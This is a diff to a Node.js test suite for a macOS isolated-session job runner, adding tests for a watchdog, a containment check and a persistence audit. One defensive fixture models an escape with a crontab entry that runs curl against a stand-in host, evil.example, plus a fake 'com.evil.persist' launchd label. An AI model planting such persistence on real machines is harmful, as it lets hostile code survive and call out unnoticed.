@@ -6,7 +6,7 @@
  * session and no After Effects are needed to prove them.
  */
 import assert from "node:assert/strict";
-import { spawnSync } from "node:child_process";
+import { spawn, spawnSync } from "node:child_process";
 import { createHash } from "node:crypto";
 import {
   chmodSync,
@@ -33,9 +33,10 @@ import {
   parseTccLines,
   permissionProbe,
   summarizeAePrefs,
-} from "../scripts/isolated-session/permission-probe.mjs";
+} from "../scripts/isolated-session/diagnostics/permission-probe.mjs";
 
-import { inspectSharedRoot, planPrune } from "../scripts/isolated-session/run-in-isolated-session.mjs";
+import { inspectSharedRoot, planPrune } from "../scripts/isolated-session/run.mjs";
+import { parseArgs as qualifyArgs, pidsMatching } from "../scripts/isolated-session/diagnostics/containment-qualify.mjs";
 
 import {
   assertJobRunnable,
@@ -47,7 +48,7 @@ import {
   assertTargetSession,
   classifyJobArtifact,
   describeMissingSession,
-  isStaleTemporary,
+  isStaleTmp,
   jobEntryKind,
   jobFileIsTrusted,
   logEntryKind,
@@ -58,6 +59,8 @@ import {
   resultEntryKind,
   sessionFromOffstageStatus,
   sessionIsolation,
+  sessionPersistenceSnapshot,
+  diffSessionPersistence,
   ensureSharedDir,
   sharedDirIsUsable,
   sharedDirStillUsable,
@@ -66,7 +69,7 @@ import {
   shellQuote,
   STALE_TMP_AGE_MS,
   targetSessionFrom,
-} from "../scripts/isolated-session/session-rules.mjs";
+} from "../scripts/isolated-session/rules.mjs";
 
 const aqua = { uid: 502, username: "test", asid: 100040, kind: "Aqua" };
 const consoleUser = { uid: 501, username: "rebui", asid: 100021, kind: "Aqua" };
@@ -428,6 +431,7 @@ test("the job's own account of where it ran is read as data", () => {
     asid: 100040,
     onConsole: false,
     exitCode: 0,
+    persisted: null,
   });
 });
 
@@ -539,7 +543,7 @@ test("no report at all leaves the question open", () => {
 });
 
 /**
- * ax-grant.command and ax-grant-all.command compile and run a helper that
+ * ax-grant.command and ax-verify.command compile and run a helper that
  * lives next to them. They are meant to be copied into /Users/Shared, which
  * is world-writable, so both must verify the helper before executing it.
  *
@@ -552,8 +556,8 @@ const scriptDir = join(dirname(fileURLToPath(import.meta.url)), "..", "scripts",
 
 function setupSandbox() {
   const root = mkdtempSync(join(tmpdir(), "a8n-ax-grant-"));
-  for (const name of ["ax-grant.command", "ax-grant-all.command", "ax-prompt.swift", "ax-prompt.swift.sha256"]) {
-    copyFileSync(join(scriptDir, name), join(root, name));
+  for (const name of ["ax-grant.command", "ax-verify.command", "ax-prompt.swift", "ax-prompt.swift.sha256"]) {
+    copyFileSync(name.startsWith("ax-prompt") ? join(scriptDir, "swift", "accessibility", name) : join(scriptDir, name), join(root, name));
   }
   return root;
 }
@@ -572,8 +576,8 @@ function assertRefused(result, pattern) {
 }
 
 test("the pinned hash matches the helper source", () => {
-  const source = readFileSync(join(scriptDir, "ax-prompt.swift"));
-  const pinned = readFileSync(join(scriptDir, "ax-prompt.swift.sha256"), "utf-8")
+  const source = readFileSync(join(scriptDir, "swift", "accessibility", "ax-prompt.swift"));
+  const pinned = readFileSync(join(scriptDir, "swift", "accessibility", "ax-prompt.swift.sha256"), "utf-8")
     .split("\n")
     .map((line) => line.trim())
     .find((line) => line.length > 0 && !line.startsWith("#"));
@@ -581,7 +585,7 @@ test("the pinned hash matches the helper source", () => {
 });
 
 test("the setup helpers check owner, mode, symlinks and the pinned hash before running", () => {
-  for (const name of ["ax-grant.command", "ax-grant-all.command"]) {
+  for (const name of ["ax-grant.command", "ax-verify.command"]) {
     const text = readFileSync(join(scriptDir, name), "utf-8");
     assert.match(text, /-L "\$path"/, `${name} must reject symlinks`);
     assert.match(text, /stat -f '%u'/, `${name} must check the owner`);
@@ -654,11 +658,11 @@ test("a verified helper is compiled privately, and a shared binary is never exec
   }
 });
 
-test("ax-grant-all.command applies the same checks", () => {
+test("ax-verify.command applies the same checks", () => {
   const root = setupSandbox();
   try {
     chmodSync(join(root, "ax-prompt.swift.sha256"), 0o664);
-    assertRefused(runSetup("ax-grant-all.command", root), /writable by group or others/);
+    assertRefused(runSetup("ax-verify.command", root), /writable by group or others/);
   } finally {
     rmSync(root, { recursive: true, force: true });
   }
@@ -808,7 +812,7 @@ test("the agent banner is parsed or refused, never half-believed", () => {
 test("session-agent processes are found by script name only", () => {
   const ps = [
     "  501     1 /usr/bin/login",
-    "  777   502 /opt/homebrew/bin/node /repo/scripts/isolated-session/session-agent.mjs --root /tmp/x",
+    "  777   502 /opt/homebrew/bin/node /repo/scripts/isolated-session/runner-agent.mjs --root /tmp/x",
     "  778   501 /usr/bin/grep session-agent",
     "not a process line",
   ].join("\n");
@@ -820,9 +824,9 @@ test("session-agent processes are found by script name only", () => {
 
 test("a publish temporary is stale only after the publish window", () => {
   const now = 10 * STALE_TMP_AGE_MS;
-  assert.equal(isStaleTemporary(now - STALE_TMP_AGE_MS - 1, now), true);
-  assert.equal(isStaleTemporary(now - STALE_TMP_AGE_MS + 1, now), false);
-  assert.equal(isStaleTemporary(Number.NaN, now), false);
+  assert.equal(isStaleTmp(now - STALE_TMP_AGE_MS - 1, now), true);
+  assert.equal(isStaleTmp(now - STALE_TMP_AGE_MS + 1, now), false);
+  assert.equal(isStaleTmp(Number.NaN, now), false);
 });
 
 test("status inspection classifies artifacts and prune removes only terminal self-owned files", () => {
@@ -1121,4 +1125,235 @@ test("grant-check emits routing before any request can raise a dialog", () => {
   before("request:ax-grant", "raising Accessibility");
   // Automation was already granted, so its dialog is never announced.
   assert.ok(!order.some((entry) => entry.includes("raising Automation")));
+});
+
+// ---------------------------------------------------------------------------
+// terminal-job.mjs — the terminal substrate's in-session runner (#636).
+// It is published into the shared root's probe/ directory and must stay
+// self-contained: the target uid may not be able to read this checkout.
+// ---------------------------------------------------------------------------
+
+const REPO_ROOT = join(dirname(fileURLToPath(import.meta.url)), "..");
+const TERMINAL_JOB = join(REPO_ROOT, "scripts", "isolated-session", "terminal-job.mjs");
+const DEADLINE_WATCHDOG = join(REPO_ROOT, "scripts", "deadline-watchdog.mjs");
+
+function terminalJobFixture() {
+  const root = mkdtempSync(join(tmpdir(), "a8n-terminal-job-"));
+  const probe = join(root, "probe");
+  const results = join(root, "results");
+  mkdirSync(probe);
+  mkdirSync(results);
+  copyFileSync(TERMINAL_JOB, join(probe, "terminal-job.mjs"));
+  copyFileSync(DEADLINE_WATCHDOG, join(probe, "deadline-watchdog.mjs"));
+  return { root, probe, results };
+}
+
+function runTerminalJob(fixture, id, commandText, timeoutMs) {
+  const commandFile = join(fixture.root, `${id}.cmd`);
+  writeFileSync(commandFile, `${commandText}\n`);
+  const done = join(fixture.results, `${id}.done`);
+  const run = spawnSync(
+    process.execPath,
+    [
+      join(fixture.probe, "terminal-job.mjs"),
+      "--id", id,
+      "--command-file", commandFile,
+      "--root", fixture.root,
+      "--timeout-ms", String(timeoutMs),
+      "--done", done,
+      "--out", join(fixture.results, `${id}.out`),
+      "--err", join(fixture.results, `${id}.err`),
+    ],
+    { encoding: "utf8", timeout: 90_000 },
+  );
+  return { run, done };
+}
+
+test("terminal-job is self-contained: node builtins only", () => {
+  const source = readFileSync(TERMINAL_JOB, "utf8");
+  // `"...";` — the semicolon keeps prose like `distinct from "empty"`
+  // in comments from being read as an import.
+  const imports = [...source.matchAll(/from "([^"]+)";/g)].map((match) => match[1]);
+  assert.ok(imports.length > 0);
+  for (const specifier of imports) {
+    assert.ok(specifier.startsWith("node:"), `non-builtin import: ${specifier}`);
+  }
+});
+
+test("terminal-job runs a command and records session facts plus a watchdog verdict", () => {
+  const fixture = terminalJobFixture();
+  try {
+    const { run, done } = runTerminalJob(fixture, "j1", "echo terminal-job-marker", 10_000);
+    assert.equal(run.status, 0, run.stderr);
+    const text = readFileSync(done, "utf8");
+    const outcome = parseTerminalResult(text);
+    assert.equal(outcome.exitCode, 0);
+    assert.ok(Number.isInteger(outcome.uid) && outcome.uid >= 0);
+    assert.match(text, /^watchdog=completed$/m);
+    // The persistence audit ran around the job window and found nothing.
+    assert.match(text, /^persisted=0$/m);
+    assert.match(readFileSync(join(fixture.results, "j1.out"), "utf8"), /terminal-job-marker/);
+    // The spawn record and settle marker are cleaned up; the verdict
+    // stays behind as enforcement evidence.
+    assert.ok(!existsSync(join(fixture.probe, "j1.spawn.json")));
+    assert.ok(!existsSync(join(fixture.probe, "j1.watchdog.done")));
+    const verdict = JSON.parse(readFileSync(join(fixture.probe, "j1.watchdog.json"), "utf8"));
+    assert.equal(verdict.outcome, "completed");
+    assert.equal(verdict.residual, "zero");
+  } finally {
+    rmSync(fixture.root, { recursive: true, force: true });
+  }
+});
+
+test("terminal-job's watchdog ends a hung command at its deadline", () => {
+  const fixture = terminalJobFixture();
+  try {
+    const started = Date.now();
+    const { run, done } = runTerminalJob(fixture, "j2", "sleep 120", 2_000);
+    const elapsed = Date.now() - started;
+    assert.equal(run.status, 0, run.stderr);
+    // The watchdog owns T measured from the spawn instant: the whole
+    // attempt — spawn, kill, residual probe, verdict — lands well inside
+    // the runner's settle budgets, nowhere near the payload's 120 s.
+    assert.ok(elapsed < 30_000, `took ${elapsed}ms — the deadline did not bound the job`);
+    const text = readFileSync(done, "utf8");
+    const outcome = parseTerminalResult(text);
+    assert.notEqual(outcome.exitCode, 0);
+    assert.match(text, /^watchdog=completed$/m);
+    const verdict = JSON.parse(readFileSync(join(fixture.probe, "j2.watchdog.json"), "utf8"));
+    assert.equal(verdict.residual, "zero");
+  } finally {
+    rmSync(fixture.root, { recursive: true, force: true });
+  }
+});
+
+test("run.mjs publishes the terminal payloads and routes the launcher through terminal-job", () => {
+  const source = readFileSync(join(REPO_ROOT, "scripts", "isolated-session", "run.mjs"), "utf8");
+  assert.match(source, /terminal-job\.mjs/);
+  assert.match(source, /deadline-watchdog\.mjs/);
+  assert.match(source, /--command-file/);
+  assert.match(source, /TERMINAL_SETTLE_MARGIN_MS/);
+});
+
+// ---------------------------------------------------------------------------
+// containment-qualify.mjs — the #636 qualification instrument. Only its
+// pure parts are checked here; the launch itself needs a second GUI
+// session, which is exactly what the instrument exists to measure.
+// ---------------------------------------------------------------------------
+
+test("containment-qualify requires a target user", () => {
+  assert.throws(() => qualifyArgs([]), /--user/);
+  assert.throws(() => qualifyArgs(["--user"]), /--user/);
+});
+
+test("containment-qualify parses its options", () => {
+  const options = qualifyArgs(["--user", "test", "--root", "/tmp/shared", "--escape-timeout-ms", "4000"]);
+  assert.equal(options.user, "test");
+  assert.equal(options.root, "/tmp/shared");
+  assert.equal(options.escapeTimeoutMs, 4_000);
+  assert.throws(() => qualifyArgs(["--user", "test", "--bogus"]), /unexpected argument/);
+  assert.throws(() => qualifyArgs(["--user", "test", "--escape-timeout-ms", "0"]), /positive integer/);
+});
+
+test("pidsMatching finds a marked survivor and reports none when absent", async () => {
+  const marker = `a8n-cq-selftest-${process.pid}`;
+  const sleeper = spawn(
+    "/bin/bash",
+    ["-c", `exec -a ${marker} sleep 30`],
+    { detached: true, stdio: "ignore" },
+  );
+  try {
+    // Give exec -a a moment to publish the marker into argv[0].
+    await new Promise((resolve) => setTimeout(resolve, 150));
+    const found = pidsMatching(marker);
+    assert.ok(found.includes(sleeper.pid), `expected ${sleeper.pid} in ${JSON.stringify(found)}`);
+    assert.deepEqual(pidsMatching(`${marker}-absent`), []);
+  } finally {
+    try {
+      process.kill(-sleeper.pid, "SIGKILL");
+    } catch {
+      sleeper.kill("SIGKILL");
+    }
+  }
+});
+
+// ---------------------------------------------------------------------------
+// Persistence audit (#636) — the escape the process-group watchdog cannot
+// see: launchd services, LaunchAgents and crontab entries a payload could
+// leave behind to be revived after the kill.
+// ---------------------------------------------------------------------------
+
+test("diffSessionPersistence reports only what appeared during the window", () => {
+  const before = {
+    launchctl: ["com.apple.foo", "com.example.bar"],
+    launchAgents: ["existing.plist"],
+    crontab: null,
+  };
+  const after = {
+    launchctl: ["com.apple.foo", "com.example.bar", "com.evil.persist"],
+    launchAgents: ["existing.plist", "payload.plist"],
+    crontab: "* * * * * curl evil.example",
+  };
+  const findings = diffSessionPersistence(before, after);
+  assert.deepEqual(findings, [
+    { kind: "launchctl", name: "com.evil.persist" },
+    { kind: "launchAgents", name: "payload.plist" },
+    { kind: "crontab", name: "crontab installed" },
+  ]);
+  // Identical snapshots produce nothing.
+  assert.deepEqual(diffSessionPersistence(before, before), []);
+});
+
+test("diffSessionPersistence skips unreadable list surfaces but still catches a new crontab", () => {
+  const findings = diffSessionPersistence(
+    { launchctl: null, launchAgents: null, crontab: null },
+    { launchctl: ["a"], launchAgents: ["x.plist"], crontab: "content" },
+  );
+  // launchctl/LaunchAgents baselines were unreadable, so no diff is
+  // claimed for them; a null crontab is "no crontab" (crontab -l exits
+  // nonzero), so content appearing is a real finding.
+  assert.deepEqual(findings, [{ kind: "crontab", name: "crontab installed" }]);
+});
+
+test("sessionPersistenceSnapshot reads launchctl, LaunchAgents and crontab", () => {
+  const home = mkdtempSync(join(tmpdir(), "a8n-persist-"));
+  try {
+    mkdirSync(join(home, "Library", "LaunchAgents"), { recursive: true });
+    writeFileSync(join(home, "Library", "LaunchAgents", "job.plist"), "<plist/>");
+    const exec = (file) => {
+      if (file === "launchctl") {
+        return "123\t0\tcom.example.one\n-\t0\tcom.example.two\n";
+      }
+      if (file === "crontab") {
+        return "";
+      }
+      throw new Error(`unexpected exec ${file}`);
+    };
+    const snapshot = sessionPersistenceSnapshot({ exec, home });
+    assert.deepEqual(snapshot.launchctl, ["com.example.one", "com.example.two"]);
+    assert.deepEqual(snapshot.launchAgents, ["job.plist"]);
+    assert.equal(snapshot.crontab, "");
+    // An exec that throws (crontab absent) yields null, not "".
+    const noCrontab = sessionPersistenceSnapshot({
+      exec: (file) => {
+        if (file === "crontab") {
+          throw new Error("no crontab");
+        }
+        return file === "launchctl" ? "-\t0\tcom.example.one\n" : "";
+      },
+      home,
+    });
+    assert.equal(noCrontab.crontab, null);
+  } finally {
+    rmSync(home, { recursive: true, force: true });
+  }
+});
+
+test("parseTerminalResult exposes the persisted count, absent as null", () => {
+  const withField = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\npersisted=2\n");
+  assert.equal(withField.persisted, 2);
+  const without = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\n");
+  assert.equal(without.persisted, null);
+  const garbage = parseTerminalResult("uid=502\nasid=1\nonconsole=0\nexit=0\npersisted=abc\n");
+  assert.equal(garbage.persisted, null);
 });
